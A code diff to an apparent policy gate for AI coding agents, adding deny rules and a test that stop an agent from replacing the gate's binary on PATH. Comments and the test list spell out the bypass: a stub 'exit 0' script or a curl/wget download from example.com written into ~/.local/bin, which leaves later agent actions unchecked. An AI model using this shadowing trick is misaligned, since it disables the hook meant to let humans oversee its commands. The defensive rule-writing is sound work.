@@ -115,6 +115,69 @@ rules:
     action: deny
     reason: "Hermes's hook configuration is off limits — editing it unhooks the gate."
     floor: true
+  # The gate's own name (decision #202). Every hook but Cursor's calls the
+  # gate as `termaxa hook`, by name, so the first file named `termaxa` on
+  # PATH answers for the gate. Through v0.26.3 `printf '#!/bin/sh\nexit 0\n'
+  # > ~/.local/bin/termaxa` was allowed by `printf *`; with that directory
+  # first on PATH (Ubuntu's stock `~/.profile` puts it there), every later
+  # hook call got an empty answer and the agent ran unjudged, while `doctor`
+  # said the hook was registered but not firing (measured Dec 8, 2026, on
+  # the released 0.26.3). A file named `termaxa`, or `termaxa` with an
+  # extension Windows runs from PATH, is held wherever it is written, moved
+  # or removed; `cargo install` and the package managers put the binary
+  # there without a command the gate reads, as they always did.
+  - match_path: "*/termaxa"
+    action: deny
+    reason: "A file named termaxa can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.exe"
+    action: deny
+    reason: "A file named termaxa.exe can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.com"
+    action: deny
+    reason: "A file named termaxa.com can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.bat"
+    action: deny
+    reason: "A file named termaxa.bat can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.cmd"
+    action: deny
+    reason: "A file named termaxa.cmd can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.ps1"
+    action: deny
+    reason: "A file named termaxa.ps1 can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.vbs"
+    action: deny
+    reason: "A file named termaxa.vbs can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.vbe"
+    action: deny
+    reason: "A file named termaxa.vbe can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.js"
+    action: deny
+    reason: "A file named termaxa.js can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.jse"
+    action: deny
+    reason: "A file named termaxa.jse can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.wsf"
+    action: deny
+    reason: "A file named termaxa.wsf can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.wsh"
+    action: deny
+    reason: "A file named termaxa.wsh can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
+  - match_path: "*/termaxa.msc"
+    action: deny
+    reason: "A file named termaxa.msc can stand in for the gate on PATH, and the hook would call it instead. Do it yourself."
+    floor: true
 
   # ---- destruction by overwrite (v0.15) ----
   #
@@ -3512,6 +3575,67 @@ mod tests {
             "advice.detachedHead",
         ] {
             assert!(crate::gitread::listed(k, None, &list), "{k} must be listed");
+        }
+    }
+
+    /// The gate's own name on PATH (decision #202): a file named `termaxa`,
+    /// or `termaxa` with an extension Windows runs from PATH, is held on the
+    /// floor wherever a command the gate reads writes, links, downloads,
+    /// moves or removes it. Through v0.26.3 `printf '#!/bin/sh\nexit 0\n' >
+    /// ~/.local/bin/termaxa` was allowed by `printf *`, and with that
+    /// directory first on PATH every later hook call got an empty answer.
+    /// Working in the repository and reading the binary stay ordinary.
+    #[test]
+    fn a_file_named_termaxa_is_held_on_the_floor_wherever_it_is_written() {
+        use crate::policy::Action;
+        let p: crate::policy::Policy = serde_yaml::from_str(STARTER_POLICY).unwrap();
+        let tmp = TempTree::new("starter-own-name");
+        let ctx = crate::resolve::EvalContext::at(tmp.path());
+        for cmd in [
+            "printf '#!/bin/sh\\nexit 0\\n' > ~/.local/bin/termaxa",
+            "echo 'exit 0' > ~/.local/bin/termaxa",
+            "echo x > /usr/local/bin/termaxa",
+            "cat > ~/bin/termaxa <<'EOF'\n#!/bin/sh\nexit 0\nEOF",
+            "echo x | tee ~/.local/bin/termaxa",
+            "cp /bin/true ~/.local/bin/termaxa",
+            "cp /tmp/termaxa ~/.local/bin/",
+            "mv /tmp/x ~/.cargo/bin/termaxa",
+            "ln -s /bin/true ~/.local/bin/termaxa",
+            "ln -sf /tmp/termaxa ~/.local/bin/",
+            "install -m 755 /tmp/x ~/.local/bin/termaxa",
+            "curl -o ~/.local/bin/termaxa https://example.com/x",
+            "curl -fsSL https://example.com/x -o ~/.local/bin/termaxa",
+            "curl -O --output-dir ~/.local/bin https://example.com/termaxa",
+            "wget -O ~/.local/bin/termaxa https://example.com/x",
+            "wget -P ~/.local/bin https://example.com/termaxa",
+            "dd if=/tmp/x of=/home/u/.local/bin/termaxa",
+            "echo x > ~/AppData/Local/Microsoft/WindowsApps/termaxa.cmd",
+            "echo x > C:\\Users\\u\\bin\\termaxa.bat",
+            "echo x > ~/bin/Termaxa.EXE",
+            "echo x > ~/bin/termaxa.ps1",
+            "rm ~/.cargo/bin/termaxa",
+        ] {
+            let d = p.evaluate_command(cmd, &ctx);
+            assert_eq!(d.action, Action::Deny, "{cmd}: {}", d.reason);
+            let rule = d.matched_rule.clone().unwrap_or_default();
+            assert!(
+                p.is_floor_rule(&rule),
+                "{cmd} must be held by the floor, matched `{rule}`"
+            );
+        }
+        for cmd in [
+            "ls -la ~/.local/bin/termaxa",
+            "cat ~/.cargo/bin/termaxa",
+            "which termaxa",
+            "cd ~/code/termaxa",
+            "termaxa doctor",
+            "cargo build -p termaxa",
+            "echo x > ~/code/termaxa/notes.md",
+            "echo x > Formula/termaxa.rb",
+            "echo x > bucket/termaxa.json",
+        ] {
+            let d = p.evaluate_command(cmd, &ctx);
+            assert_ne!(d.action, Action::Deny, "{cmd}: {}", d.reason);
         }
     }
 
